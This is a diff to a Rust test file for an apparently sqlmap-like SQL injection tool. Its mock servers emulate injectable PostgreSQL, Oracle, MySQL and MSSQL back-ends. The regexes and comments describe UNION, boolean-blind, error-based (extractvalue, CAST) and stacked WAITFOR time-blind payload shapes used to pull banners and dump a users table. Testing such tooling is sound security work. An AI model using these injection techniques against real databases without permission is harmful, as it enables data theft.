@@ -188,19 +188,42 @@ fn value_of(expr_raw: &str) -> Option<String> {
 
 /// Decide whether an injected boolean condition is true against the oracle.
 fn truthy(id: &str) -> bool {
-    // ASCII(SUBSTRING((expr),pos,1)) > n
+    // A trailing PostgreSQL `::text` cast (see `Dialect::length`'s doc
+    // comment), or MSSQL's `CAST(expr AS NVARCHAR(4000))` wrapper (see
+    // `Dialect::char_code_at`'s doc comment), isn't part of the expression
+    // `value_of` understands.
+    let strip_cast = |s: &str| -> String {
+        let s = s.trim();
+        if let Some(rest) = s.strip_prefix("CAST(") {
+            if let Some(as_pos) = rest.rfind(" AS ") {
+                return rest[..as_pos].to_string();
+            }
+        }
+        s.trim_end_matches("::text").to_string()
+    };
+
+    // ASCII(SUBSTRING((expr),pos,1)) > n (MySQL/MSSQL comma form).
     let char_re = Regex::new(r"ASCII\(SUBSTRING\((.*),(\d+),1\)\)>(-?\d+)").unwrap();
     if let Some(c) = char_re.captures(id) {
-        let v = value_of(&c[1]).unwrap_or_default();
+        let v = value_of(&strip_cast(&c[1])).unwrap_or_default();
         let pos: usize = c[2].parse().unwrap();
         let n: i64 = c[3].parse().unwrap();
         let code = v.as_bytes().get(pos - 1).map(|b| *b as i64).unwrap_or(0);
         return code > n;
     }
-    // LENGTH(expr) <op> n
-    let len_re = Regex::new(r"LENGTH\((.*)\)([<>])(-?\d+)").unwrap();
+    // ASCII(SUBSTRING(expr FROM pos FOR 1)) > n (PostgreSQL/SQL-standard form).
+    let char_re_from = Regex::new(r"ASCII\(SUBSTRING\((.*) FROM (\d+) FOR 1\)\)>(-?\d+)").unwrap();
+    if let Some(c) = char_re_from.captures(id) {
+        let v = value_of(&strip_cast(&c[1])).unwrap_or_default();
+        let pos: usize = c[2].parse().unwrap();
+        let n: i64 = c[3].parse().unwrap();
+        let code = v.as_bytes().get(pos - 1).map(|b| *b as i64).unwrap_or(0);
+        return code > n;
+    }
+    // LENGTH(expr) <op> n (MySQL/PostgreSQL/Oracle/SQLite) or LEN(expr) (MSSQL).
+    let len_re = Regex::new(r"(?:LENGTH|LEN)\((.*)\)([<>])(-?\d+)").unwrap();
     if let Some(c) = len_re.captures(id) {
-        let v = value_of(&c[1]).unwrap_or_default();
+        let v = value_of(&strip_cast(&c[1])).unwrap_or_default();
         let len = v.len() as i64;
         let n: i64 = c[3].parse().unwrap();
         return if &c[2] == ">" { len > n } else { len < n };
@@ -234,8 +257,12 @@ impl Respond for UnionResponder {
         }
         // Establish: literal marker probe — reflect the marker.
         if let Some(m) = Regex::new(r"rSmAp[0-9a-f]{8}").unwrap().find(&id) {
+            // A real reflected row sits inside the normal page template, not
+            // a bare dump of the marker — baseline-similarity is what tells
+            // a genuine reflection apart from the marker merely being echoed
+            // inside a DB error (see `marker_reflected`'s doc comment).
             return ResponseTemplate::new(200)
-                .set_body_string(format!("<html>row: {}</html>", m.as_str()));
+                .set_body_string(format!("{WELCOME} row: {}", m.as_str()));
         }
         // Fingerprint boolean probes.
         if id.contains("1=2") {
@@ -262,6 +289,120 @@ async fn union_retrieves_banner() {
 
     assert_eq!(report.strategy.as_deref(), Some("UNION query"));
     assert_eq!(report.banner.as_deref(), Some(BANNER));
+}
+
+/// Regression test: on a real PostgreSQL 16+ target, a bare `0x...` literal
+/// (MySQL's marker form, used unconditionally before this fix) is parsed as
+/// PG16's new hex *integer* literal — not a byte string — so the marker text
+/// never appears in the page and retrieval silently returns nothing. This
+/// mock speaks PostgreSQL's real wrapping shape instead: quoted markers,
+/// `CONCAT(...)` (PG supports it variadic, unlike Oracle).
+struct PgUnionResponder;
+impl Respond for PgUnionResponder {
+    fn respond(&self, req: &wiremock::Request) -> ResponseTemplate {
+        let id = id_of(req);
+        const PRE: &str = "CONCAT('qQrSmp',(";
+        const POST: &str = "),'pMsRqQ')";
+        if let Some(start) = id.find(PRE) {
+            let after = start + PRE.len();
+            if let Some(end_rel) = id[after..].find(POST) {
+                let expr = &id[after..after + end_rel];
+                let val = value_of(expr).unwrap_or_default();
+                return ResponseTemplate::new(200)
+                    .set_body_string(format!("<html>col: {MARK_PRE}{val}{MARK_POST}</html>"));
+            }
+        }
+        if let Some(m) = Regex::new(r"rSmAp[0-9a-f]{8}").unwrap().find(&id) {
+            // A real reflected row sits inside the normal page template, not
+            // a bare dump of the marker — baseline-similarity is what tells
+            // a genuine reflection apart from the marker merely being echoed
+            // inside a DB error (see `marker_reflected`'s doc comment).
+            return ResponseTemplate::new(200)
+                .set_body_string(format!("{WELCOME} row: {}", m.as_str()));
+        }
+        if id.contains("1=2") {
+            return ResponseTemplate::new(200).set_body_string(NOT_FOUND);
+        }
+        ResponseTemplate::new(200).set_body_string(WELCOME)
+    }
+}
+
+/// Regression test: Oracle's `CONCAT` takes exactly two arguments (ORA-00909
+/// on three), so its wrapping must use `||` instead — never reached before
+/// this fix, since `retrieve_union` always emitted a 3-argument `CONCAT`.
+struct OracleUnionResponder;
+impl Respond for OracleUnionResponder {
+    fn respond(&self, req: &wiremock::Request) -> ResponseTemplate {
+        let id = id_of(req);
+        const PRE: &str = "'qQrSmp'||(";
+        const POST: &str = ")||'pMsRqQ'";
+        if let Some(start) = id.find(PRE) {
+            let after = start + PRE.len();
+            if let Some(end_rel) = id[after..].find(POST) {
+                let expr = &id[after..after + end_rel];
+                let val = value_of(expr).unwrap_or_default();
+                return ResponseTemplate::new(200)
+                    .set_body_string(format!("<html>col: {MARK_PRE}{val}{MARK_POST}</html>"));
+            }
+        }
+        if let Some(m) = Regex::new(r"rSmAp[0-9a-f]{8}").unwrap().find(&id) {
+            // A real reflected row sits inside the normal page template, not
+            // a bare dump of the marker — baseline-similarity is what tells
+            // a genuine reflection apart from the marker merely being echoed
+            // inside a DB error (see `marker_reflected`'s doc comment).
+            return ResponseTemplate::new(200)
+                .set_body_string(format!("{WELCOME} row: {}", m.as_str()));
+        }
+        if id.contains("1=2") {
+            return ResponseTemplate::new(200).set_body_string(NOT_FOUND);
+        }
+        ResponseTemplate::new(200).set_body_string(WELCOME)
+    }
+}
+
+#[tokio::test]
+async fn union_retrieves_value_postgres() {
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(PgUnionResponder)
+        .mount(&server)
+        .await;
+
+    // --sql-query drives a known mock-recognized expression directly, so
+    // this test isolates the wrapping mechanism from Oracle/PG-specific
+    // banner() SQL (covered separately by dialect.rs's own unit tests).
+    let mut ctx = make_ctx(&server.uri(), vec![Technique::Union]);
+    ctx.forced_dbms = Some(Dbms::PostgreSql);
+    let req = EnumRequest {
+        sql_query: Some("SELECT @@version".to_string()),
+        ..Default::default()
+    };
+    let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
+
+    assert_eq!(report.strategy.as_deref(), Some("UNION query"));
+    let (_, v) = report.sql_query.expect("expected a sql-query result");
+    assert_eq!(v.as_deref(), Some(BANNER));
+}
+
+#[tokio::test]
+async fn union_retrieves_value_oracle() {
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(OracleUnionResponder)
+        .mount(&server)
+        .await;
+
+    let mut ctx = make_ctx(&server.uri(), vec![Technique::Union]);
+    ctx.forced_dbms = Some(Dbms::Oracle);
+    let req = EnumRequest {
+        sql_query: Some("SELECT @@version".to_string()),
+        ..Default::default()
+    };
+    let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
+
+    assert_eq!(report.strategy.as_deref(), Some("UNION query"));
+    let (_, v) = report.sql_query.expect("expected a sql-query result");
+    assert_eq!(v.as_deref(), Some(BANNER));
 }
 
 // ---------------------------------------------------------------------------
@@ -438,6 +579,34 @@ async fn union_runs_sql_query() {
     assert_eq!(v.as_deref(), Some(BANNER));
 }
 
+/// Regression test: PostgreSQL's `LENGTH`/`SUBSTRING` have no numeric
+/// overload (every other back-end here implicitly converts), so reading a
+/// *numeric* value — a row count, exactly what `dump_count`/`columns_count`
+/// etc. are — through the boolean-blind channel errored outright on a real
+/// PostgreSQL target: "function length(bigint) does not exist". UNION/error
+/// retrieval never hit this (their own wrapping casts to text already),
+/// which is why it went undetected until a live run forced boolean-blind.
+#[tokio::test]
+async fn boolean_blind_retrieves_numeric_value_postgres() {
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(BooleanResponder)
+        .mount(&server)
+        .await;
+
+    let mut ctx = make_ctx(&server.uri(), vec![Technique::BooleanBlind]);
+    ctx.forced_dbms = Some(Dbms::PostgreSql);
+    let req = EnumRequest {
+        sql_query: Some("SELECT COUNT(*) FROM users".to_string()),
+        ..Default::default()
+    };
+    let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
+
+    assert_eq!(report.strategy.as_deref(), Some("boolean-based blind"));
+    let (_, v) = report.sql_query.expect("expected a sql-query result");
+    assert_eq!(v.as_deref(), Some("2"));
+}
+
 #[tokio::test]
 async fn boolean_blind_sql_shell_runs_queries() {
     let server = wiremock::MockServer::start().await;
@@ -482,8 +651,20 @@ struct ErrorResponder;
 impl Respond for ErrorResponder {
     fn respond(&self, req: &wiremock::Request) -> ResponseTemplate {
         let id = id_of(req);
-        if id.contains("extractvalue") || id.contains("updatexml") || id.contains("floor(rand") {
-            // Surface the banner inside a MySQL XPATH error (0x7e == '~').
+        // Mirrors real MySQL 8.0: the XPATH error echoes the *whole* computed
+        // expression verbatim after the leading '~', including any '~' that
+        // appears inside it (e.g. a multi-column dump row's `~|~` separator).
+        const PRE: &str = "extractvalue(1,concat(0x7e,(";
+        if let Some(start) = id.find(PRE) {
+            let after = start + PRE.len();
+            if let Some(end_rel) = id[after..].rfind(")))") {
+                let expr = &id[after..after + end_rel];
+                let val = value_of(expr).unwrap_or_default();
+                return ResponseTemplate::new(200)
+                    .set_body_string(format!("XPATH syntax error: '~{val}' in /app.php:12"));
+            }
+        }
+        if id.contains("updatexml") || id.contains("floor(rand") {
             return ResponseTemplate::new(200)
                 .set_body_string(format!("XPATH syntax error: '~{BANNER}'"));
         }
@@ -510,6 +691,37 @@ async fn error_based_retrieves_banner() {
     assert_eq!(report.banner.as_deref(), Some(BANNER));
 }
 
+/// Regression test: a multi-column dump row contains the `~|~` ROW_SEP
+/// inside the error-surfaced value itself. The slicer must not mistake that
+/// inner `~` for the closing delimiter and truncate after the first field
+/// (found against a real MySQL 8.0 target; see `slice_error_value`).
+#[tokio::test]
+async fn error_based_dumps_full_multi_column_row() {
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(ErrorResponder)
+        .mount(&server)
+        .await;
+
+    let ctx = make_ctx(&server.uri(), vec![Technique::Error]);
+    let req = EnumRequest {
+        dump: true,
+        db: Some(CURRENT_DB.to_string()),
+        table: Some("users".to_string()),
+        ..Default::default()
+    };
+    let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
+
+    let dump = report.dump.expect("expected a dump");
+    assert_eq!(
+        dump.rows,
+        vec![
+            vec![Some("1".to_string()), Some("alice".to_string())],
+            vec![Some("2".to_string()), Some("bob".to_string())],
+        ]
+    );
+}
+
 #[tokio::test]
 async fn enumeration_without_injection_yields_no_strategy() {
     let server = wiremock::MockServer::start().await;
@@ -526,4 +738,94 @@ async fn enumeration_without_injection_yields_no_strategy() {
     let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
     assert!(report.strategy.is_none());
     assert!(!report.has_data());
+}
+
+// ---------------------------------------------------------------------------
+// Error-based on a non-MySQL back-end (PostgreSQL)
+// ---------------------------------------------------------------------------
+
+/// Emulates PostgreSQL error-based extraction: a text→int cast payload makes
+/// the server echo the wrapped value inside a PG `invalid input syntax` error.
+struct PgErrorResponder;
+impl Respond for PgErrorResponder {
+    fn respond(&self, req: &wiremock::Request) -> ResponseTemplate {
+        let id = id_of(req);
+        if id.contains("CAST") && (id.contains("AS INT") || id.contains("::INT")) {
+            // PG surfaces the bad value; the engine slices it from between
+            // the two occurrences of the literal error mark.
+            return ResponseTemplate::new(200).set_body_string(format!(
+                "PostgreSQL query failed: ERROR: invalid input syntax for integer: \"qQsRmP{BANNER}qQsRmP\""
+            ));
+        }
+        ResponseTemplate::new(200).set_body_string(WELCOME)
+    }
+}
+
+#[tokio::test]
+async fn error_based_retrieves_banner_postgres() {
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(PgErrorResponder)
+        .mount(&server)
+        .await;
+
+    // Force the PostgreSQL dialect so its error pack (not MySQL's) is used.
+    let mut ctx = make_ctx(&server.uri(), vec![Technique::Error]);
+    ctx.forced_dbms = Some(Dbms::PostgreSql);
+    let req = EnumRequest {
+        banner: true,
+        ..Default::default()
+    };
+    let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
+
+    assert_eq!(report.strategy.as_deref(), Some("error-based"));
+    assert_eq!(report.dbms, Some(Dbms::PostgreSql));
+    assert_eq!(report.banner.as_deref(), Some(BANNER));
+}
+
+// ---------------------------------------------------------------------------
+// Time-blind via a stacked query (MSSQL)
+// ---------------------------------------------------------------------------
+
+/// Emulates MSSQL stacked-query time-blind: the probe terminates the original
+/// statement and appends `;IF (cond) WAITFOR DELAY '0:0:N'`. The oracle
+/// evaluates `cond` exactly as the boolean oracle does and delays the
+/// response only when it is true.
+struct MsSqlStackedTimeResponder;
+impl Respond for MsSqlStackedTimeResponder {
+    fn respond(&self, req: &wiremock::Request) -> ResponseTemplate {
+        let id = id_of(req);
+        let re = Regex::new(r"IF \((.*)\) WAITFOR DELAY '0:0:\d+'").unwrap();
+        if let Some(c) = re.captures(&id) {
+            if truthy(&c[1]) {
+                return ResponseTemplate::new(200)
+                    .set_delay(Duration::from_millis(1200))
+                    .set_body_string(WELCOME);
+            }
+        }
+        ResponseTemplate::new(200).set_body_string(WELCOME)
+    }
+}
+
+#[tokio::test]
+async fn mssql_stacked_time_blind_retrieves_banner() {
+    let server = wiremock::MockServer::start().await;
+    wiremock::Mock::given(wiremock::matchers::method("GET"))
+        .respond_with(MsSqlStackedTimeResponder)
+        .mount(&server)
+        .await;
+
+    // Force MSSQL: its dialect has no inline conditional sleep, so establish
+    // must fall back to the stacked-query WAITFOR path (confirm_time).
+    let mut ctx = make_ctx(&server.uri(), vec![Technique::TimeBlind]);
+    ctx.forced_dbms = Some(Dbms::MsSql);
+    let req = EnumRequest {
+        banner: true,
+        ..Default::default()
+    };
+    let report = rsmap_core::run_enumeration(&ctx, &req, None).await.unwrap();
+
+    assert_eq!(report.strategy.as_deref(), Some("time-based blind"));
+    assert_eq!(report.dbms, Some(Dbms::MsSql));
+    assert_eq!(report.banner.as_deref(), Some(BANNER));
 }
